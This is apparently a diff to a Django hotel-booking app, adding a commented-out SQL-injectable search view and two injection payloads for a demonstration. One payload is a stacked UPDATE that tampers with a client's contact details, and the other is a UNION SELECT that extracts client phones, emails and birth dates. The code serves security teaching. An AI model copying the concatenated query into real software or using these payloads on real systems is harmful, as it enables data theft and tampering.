@@ -429,3 +429,32 @@ def search(request):
             rows = cur.fetchall()
     return render(request, 'ui/search.html', {'q': q, 'rows': rows})
 
+# Код для демонстрации инъекции
+'''@login_required
+def search(request):
+    q = request.GET.get('q', '').strip()
+    rows = []
+    if q:
+        like = '%' + q + '%'
+        with connection.cursor() as cur:
+            # УЯЗВИМОСТЬ: склейка без параметров  стековые запросы ---
+            cur.execute("SELECT c.last_name || ' ' || c.first_name, b.id, b.status, b.check_in, "
+                        "b.check_out, r.room_number, h.name, s.total_cost "
+                        "FROM clients c "
+                        "JOIN bookings b ON b.client_id = c.id "
+                        "LEFT JOIN stays s ON s.booking_id = b.id "
+                        "LEFT JOIN rooms r ON r.id = s.room_id "
+                        "LEFT JOIN hotels h ON h.id = r.hotel_id "
+                        "WHERE c.last_name ILIKE '" + like + "' "
+                        "ORDER BY b.check_in DESC LIMIT 100")
+            try:
+                rows = cur.fetchall()
+            except Exception:
+                rows = []     # последний оператор не вернул строк — страница «нормальная»
+    return render(request, 'ui/search.html', {'q': q, 'rows': rows})'''
+
+# через админа создаём нового клиента, через портье меняем его данные, инъекция в том, что у портье не должно быть доступа к клиентам и тем более правки их
+''' '; UPDATE clients SET email='взломано@зло.ру', phone='666-000-00-01' WHERE last_name='Секретный'; -- '''
+
+# через портье получаем информацию о клентах, которая скрыта от него
+'''' ' AND 1=2 UNION SELECT c.last_name || ' ' || c.first_name || ' | тел: ' || c.phone || ' | почта: ' || COALESCE(c.email,'—') || ' | род.: ' || COALESCE(c.birth_date::text,'—'), NULL, NULL, NULL, NULL, NULL, NULL, NULL FROM clients c LIMIT 30 --'''
